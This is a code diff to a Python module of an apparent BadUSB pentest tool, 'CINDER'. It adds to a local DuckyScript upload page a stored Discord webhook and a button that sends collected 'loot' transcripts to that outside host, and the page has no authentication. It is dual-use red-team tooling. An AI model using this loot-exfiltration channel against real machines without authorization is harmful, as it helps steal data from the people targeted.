@@ -1,8 +1,9 @@
-"""Tiny local upload page for adding user DuckyScript files.
+"""Local upload page for DuckyScript files and optional Discord webhook.
 
-Start it from Payloads -> BadUSB, open the shown URL on a phone/laptop on the
-same Wi-Fi, and drag .duck/.txt files onto the page.  Files are written to the
-normal user script folder; nothing is executed by the upload page.
+Start it from Payloads -> BadUSB, open the shown URL on the same Wi-Fi, and
+drag .duck/.txt files onto the page.  The same page can store a Discord webhook
+locally on the device and manually send a saved transcript.  Files are never
+executed or uploaded automatically.
 """
 
 from __future__ import annotations
@@ -11,6 +12,8 @@ import json
 import re
 import socket
 import threading
+import urllib.parse
+import urllib.request
 from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 
@@ -19,7 +22,9 @@ from ..config import Paths
 PORT = 8081
 MAX_BYTES = 256 * 1024
 NAME_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9 ._-]{0,80}\.(duck|txt)$", re.IGNORECASE)
-
+WEBHOOK_RE = re.compile(
+    r"^https://(?:discord|discordapp)\.com/api/webhooks/\d+/[A-Za-z0-9._-]+$"
+)
 _state: dict[str, object] = {"server": None, "thread": None}
 
 
@@ -40,15 +45,12 @@ def page_url() -> str:
 
 
 def running() -> bool:
-    server = _state.get("server")
-    return server is not None
+    return _state.get("server") is not None
 
 
 def validate_name(name: str) -> str | None:
     name = Path(str(name or "")).name.strip()
-    if not NAME_RE.match(name):
-        return None
-    return name
+    return name if NAME_RE.match(name) else None
 
 
 def save_script(paths: Paths, name: str, content: str) -> tuple[bool, str]:
@@ -64,6 +66,87 @@ def save_script(paths: Paths, name: str, content: str) -> tuple[bool, str]:
     return True, f"saved {safe}"
 
 
+def webhook_file(paths: Paths) -> Path:
+    return paths.data / "badusb" / "webhook.txt"
+
+
+def validate_webhook(url: str) -> str | None:
+    url = str(url or "").strip()
+    return url if WEBHOOK_RE.match(url) else None
+
+
+def set_webhook(paths: Paths, url: str) -> tuple[bool, str]:
+    if not url.strip():
+        try:
+            webhook_file(paths).unlink()
+        except OSError:
+            pass
+        return True, "webhook cleared"
+    value = validate_webhook(url)
+    if not value:
+        return False, "expected a Discord webhook URL"
+    target = webhook_file(paths)
+    target.parent.mkdir(parents=True, exist_ok=True)
+    target.write_text(value + "\n", encoding="utf-8")
+    try:
+        target.chmod(0o600)
+    except OSError:
+        pass
+    return True, "webhook saved on this device"
+
+
+def get_webhook(paths: Paths) -> str:
+    try:
+        return webhook_file(paths).read_text(encoding="utf-8").strip()
+    except OSError:
+        return ""
+
+
+def mask_webhook(url: str) -> str:
+    if not url:
+        return ""
+    tail = url.rsplit("/", 1)[-1]
+    return "https://discord.com/api/webhooks/…/" + (tail[-4:] if len(tail) > 4 else "****")
+
+
+def transcript_dir(paths: Paths) -> Path:
+    return paths.data / "loot" / "ducky"
+
+
+def transcript_files(paths: Paths) -> list[Path]:
+    try:
+        return sorted(transcript_dir(paths).glob("*.log"), reverse=True)
+    except OSError:
+        return []
+
+
+def read_transcript(paths: Paths, name: str) -> tuple[Path | None, str]:
+    safe = Path(str(name or "")).name
+    if not safe.endswith(".log"):
+        return None, "invalid transcript name"
+    target = transcript_dir(paths) / safe
+    try:
+        return target, target.read_text(encoding="utf-8", errors="replace")
+    except OSError as exc:
+        return None, str(exc)
+
+
+def send_webhook(url: str, content: str) -> tuple[bool, str]:
+    if not validate_webhook(url):
+        return False, "webhook not configured"
+    body = json.dumps({"content": content[:1950]}).encode("utf-8")
+    request = urllib.request.Request(
+        url, data=body, method="POST",
+        headers={"Content-Type": "application/json", "User-Agent": "CINDER-BadUSB/1.0"},
+    )
+    try:
+        with urllib.request.urlopen(request, timeout=12) as response:
+            response.read(2048)
+            return True, f"sent ({response.status})"
+    except Exception as exc:
+        return False, str(exc)[:120]
+
+
 HTML = r"""<!doctype html>
 <html lang="en">
 <head>
@@ -72,39 +155,101 @@ HTML = r"""<!doctype html>
 <title>CINDER Ducky Upload</title>
 <style>
 :root{color-scheme:dark}body{margin:0;background:#080e0c;color:#e2eee8;
-font:16px system-ui,sans-serif;display:grid;place-items:center;min-height:100vh}
-main{width:min(680px,92vw)}h1{color:#70ffb0;font-size:24px;margin:0 0 6px}
-p{color:#9bb5a8;line-height:1.45}.warn{color:#ffd166}
-#drop{border:2px dashed #335b46;border-radius:14px;padding:44px 20px;text-align:center;
+font:16px system-ui,sans-serif;padding:24px}main{width:min(760px,92vw);margin:auto}
+h1{color:#70ffb0;font-size:24px;margin:0 0 6px}h2{color:#b7d8c6;font-size:16px;margin:24px 0 8px}
+p{color:#9bb5a8;line-height:1.45}.warn{color:#ffd166}.note{font-size:13px;color:#7b9b8b}
+#drop{border:2px dashed #335b46;border-radius:14px;padding:34px 20px;text-align:center;
 background:#0d1713;cursor:pointer;transition:.15s}#drop.over{border-color:#70ffb0;background:#12251c}
-#drop strong{display:block;font-size:20px;color:#e2eee8;margin-bottom:8px}
-#log{margin-top:14px;white-space:pre-wrap;font:13px ui-monospace,monospace;color:#70ffb0}
-input{display:none}.note{font-size:13px;color:#7b9b8b}
+#drop strong{display:block;font-size:19px;color:#e2eee8;margin-bottom:6px}
+input{display:none}.row{display:flex;gap:8px;flex-wrap:wrap}
+input[type=password]{flex:1;min-width:260px;background:#0d1713;border:1px solid #335b46;
+border-radius:8px;color:#e2eee8;padding:10px;font:13px ui-monospace,monospace}
+button{background:#12251c;border:1px solid #335b46;color:#70ffb0;border-radius:8px;
+padding:10px 14px;font-weight:600;cursor:pointer}button:hover{background:#1b3a2b}
+#log,#preview{margin-top:12px;white-space:pre-wrap;font:13px ui-monospace,monospace;
+color:#70ffb0;background:#0d1713;border:1px solid #1f392c;border-radius:8px;padding:10px;
+max-height:260px;overflow:auto}.file{display:flex;align-items:center;justify-content:space-between;
+gap:8px;border-bottom:1px solid #1f392c;padding:8px 0}.file span{font:13px ui-monospace,monospace}
 </style>
 </head>
 <body><main>
-<h1>CINDER / DuckyScript upload</h1>
-<p>Drag <code>.duck</code> or <code>.txt</code> files below, or click to choose files.</p>
-<p class="warn">Authorized use only. Files are stored, not executed automatically.</p>
+<h1>CINDER / DuckyScript</h1>
+<p>Drag <code>.duck</code>/<code>.txt</code> files below, or configure a Discord
+webhook for manual transcript sharing.</p>
+<p class="warn">Authorized use only. Files are stored locally and never executed
+automatically. Transcripts are sent only when you press Send.</p>
+
 <div id="drop"><strong>Drop DuckyScript files here</strong><span class="note">max 256 KB each</span></div>
 <input id="file" type="file" multiple accept=".duck,.txt,text/plain">
+
+<h2>Discord webhook (on this device only)</h2>
+<div class="row"><input id="webhook" type="password" placeholder="https://discord.com/api/webhooks/…"><button id="save">Save</button><button id="test">Send test</button></div>
+<p class="note" id="hookstatus">checking…</p>
+
+<h2>Loot transcripts</h2>
+<div id="transcripts"></div>
 <div id="log"></div>
+<h2>Preview</h2>
+<pre id="preview">Select Preview on a transcript.</pre>
 </main>
 <script>
 const drop=document.getElementById('drop'), input=document.getElementById('file'), log=document.getElementById('log');
+const hook=document.getElementById('webhook'), hookstatus=document.getElementById('hookstatus');
+const transcripts=document.getElementById('transcripts'), preview=document.getElementById('preview');
+function note(s){log.textContent += (log.textContent?'\n':'')+s;}
 async function upload(file){
-  if(!/\.(duck|txt)$/i.test(file.name)){log.textContent += `\n${file.name}: not .duck/.txt`; return;}
+  if(!/\.(duck|txt)$/i.test(file.name)){note(`${file.name}: not .duck/.txt`);return;}
   const text=await file.text();
   const r=await fetch('/upload',{method:'POST',headers:{'Content-Type':'application/json'},
     body:JSON.stringify({name:file.name,content:text})});
   const data=await r.json().catch(()=>({message:'bad response'}));
-  log.textContent += `\n${file.name}: ${data.message||r.status}`;
+  note(`${file.name}: ${data.message||r.status}`); await loadFiles();
 }
 drop.onclick=()=>input.click();
 input.onchange=async()=>{for(const f of input.files) await upload(f); input.value='';};
 for(const ev of ['dragenter','dragover']){drop.addEventListener(ev,e=>{e.preventDefault();drop.classList.add('over');});}
 for(const ev of ['dragleave','drop']){drop.addEventListener(ev,e=>{e.preventDefault();drop.classList.remove('over');});}
 drop.addEventListener('drop',async e=>{for(const f of e.dataTransfer.files) await upload(f);});
+async function loadStatus(){
+  const d=await fetch('/status').then(r=>r.json()).catch(()=>({}));
+  hookstatus.textContent=d.webhook_set?`configured: ${d.masked}`:'no webhook configured';
+}
+document.getElementById('save').onclick=async()=>{
+  const r=await fetch('/webhook',{method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({url:hook.value.trim()})});
+  const d=await r.json().catch(()=>({message:'bad response'}));
+  note(`webhook: ${d.message||r.status}`); hook.value=''; await loadStatus();
+};
+document.getElementById('test').onclick=async()=>{
+  const r=await fetch('/webhook/test',{method:'POST',headers:{'Content-Type':'application/json'},body:'{}'});
+  const d=await r.json().catch(()=>({message:'bad response'}));
+  note(`test: ${d.message||r.status}`); await loadStatus();
+};
+async function loadFiles(){
+  const rows=await fetch('/transcripts').then(r=>r.json()).catch(()=>[]);
+  transcripts.replaceChildren();
+  if(!rows.length){transcripts.textContent='No transcripts yet.';return;}
+  for(const row of rows){
+    const div=document.createElement('div');div.className='file';
+    const span=document.createElement('span');span.textContent=`${row.name}  ${row.size}B`;
+    const a=document.createElement('button');a.textContent='Preview';a.onclick=()=>view(row.name);
+    const b=document.createElement('button');b.textContent='Send';b.onclick=()=>send(row.name);
+    const wrap=document.createElement('div');wrap.className='row';wrap.append(a,b);
+    div.append(span,wrap);transcripts.append(div);
+  }
+}
+async function view(name){
+  const text=await fetch('/transcript?name='+encodeURIComponent(name)).then(r=>r.text());
+  preview.textContent=text;
+}
+async function send(name){
+  if(!confirm(`Send ${name} to the configured webhook?`))return;
+  const r=await fetch('/transcripts/send',{method:'POST',headers:{'Content-Type':'application/json'},
+    body:JSON.stringify({name})});
+  const d=await r.json().catch(()=>({message:'bad response'}));
+  note(`send ${name}: ${d.message||r.status}`);
+}
+loadStatus();loadFiles();
 </script></body></html>
 """
 
@@ -124,41 +269,86 @@ class Handler(BaseHTTPRequestHandler):
         self.end_headers()
         self.wfile.write(data)
 
-    def do_GET(self):  # noqa: N802
-        if self.path.split("?", 1)[0] in ("/", "/index.html"):
-            self._send(200, HTML)
-        else:
-            self._send(404, "not found", "text/plain; charset=utf-8")
-
-    def do_POST(self):  # noqa: N802
-        if self.path.split("?", 1)[0] != "/upload":
-            self._send(404, "not found", "text/plain; charset=utf-8")
-            return
+    def _json(self):
         try:
             length = int(self.headers.get("Content-Length", "0"))
         except ValueError:
             length = 0
         if length <= 0 or length > MAX_BYTES + 8192:
-            self._send(413, json.dumps({"ok": False, "message": "file too large"}),
-                       "application/json")
-            return
+            return None
         try:
-            payload = json.loads(self.rfile.read(length).decode("utf-8"))
-            name = str(payload.get("name", ""))
-            content = str(payload.get("content", ""))
+            return json.loads(self.rfile.read(length).decode("utf-8"))
         except (ValueError, UnicodeDecodeError):
-            self._send(400, json.dumps({"ok": False, "message": "bad JSON"}),
-                       "application/json")
-            return
+            return None
+
+    def do_GET(self):  # noqa: N802
         paths = getattr(self.server, "paths", None)
+        parsed = urllib.parse.urlparse(self.path)
+        if parsed.path in ("/", "/index.html"):
+            self._send(200, HTML)
+        elif parsed.path == "/status":
+            webhook = get_webhook(paths) if paths else ""
+            self._send(200, json.dumps({
+                "webhook_set": bool(webhook),
+                "masked": mask_webhook(webhook),
+            }), "application/json")
+        elif parsed.path == "/transcripts":
+            rows = []
+            if paths:
+                for path in transcript_files(paths):
+                    try:
+                        rows.append({"name": path.name, "size": path.stat().st_size})
+                    except OSError:
+                        pass
+            self._send(200, json.dumps(rows), "application/json")
+        elif parsed.path == "/transcript":
+            name = urllib.parse.parse_qs(parsed.query).get("name", [""])[0]
+            _path, text = read_transcript(paths, name) if paths else (None, "no storage")
+            self._send(200, text, "text/plain; charset=utf-8")
+        else:
+            self._send(404, "not found", "text/plain; charset=utf-8")
+
+    def do_POST(self):  # noqa: N802
+        paths = getattr(self.server, "paths", None)
+        route = urllib.parse.urlparse(self.path).path
         if paths is None:
-            self._send(503, json.dumps({"ok": False, "message": "no storage"}),
-                       "application/json")
+            self._send(503, json.dumps({"message": "no storage"}), "application/json")
             return
-        ok, message = save_script(paths, name, content)
-        self._send(200 if ok else 400,
-                   json.dumps({"ok": ok, "message": message}),
-                   "application/json")
+        if route == "/upload":
+            payload = self._json()
+            if not isinstance(payload, dict):
+                self._send(400, json.dumps({"message": "bad JSON"}), "application/json")
+                return
+            ok, message = save_script(paths, str(payload.get("name", "")),
+                                      str(payload.get("content", "")))
+            self._send(200 if ok else 400, json.dumps({"ok": ok, "message": message}),
+                       "application/json")
+        elif route == "/webhook":
+            payload = self._json()
+            if not isinstance(payload, dict):
+                self._send(400, json.dumps({"message": "bad JSON"}), "application/json")
+                return
+            ok, message = set_webhook(paths, str(payload.get("url", "")))
+            self._send(200 if ok else 400,
+                       json.dumps({"ok": ok, "message": message}), "application/json")
+        elif route == "/webhook/test":
+            webhook = get_webhook(paths)
+            ok, message = send_webhook(webhook, "CINDER Ducky webhook test")
+            self._send(200 if ok else 400,
+                       json.dumps({"ok": ok, "message": message}), "application/json")
+        elif route == "/transcripts/send":
+            payload = self._json()
+            name = str(payload.get("name", "")) if isinstance(payload, dict) else ""
+            path, text = read_transcript(paths, name)
+            if path is None:
+                self._send(404, json.dumps({"ok": False, "message": text}),
+                           "application/json")
+                return
+            ok, message = send_webhook(get_webhook(paths), text)
+            self._send(200 if ok else 400,
+                       json.dumps({"ok": ok, "message": message}), "application/json")
+        else:
+            self._send(404, "not found", "text/plain; charset=utf-8")
 
 
 def start(paths: Paths, host: str = "0.0.0.0", port: int = PORT) -> str:
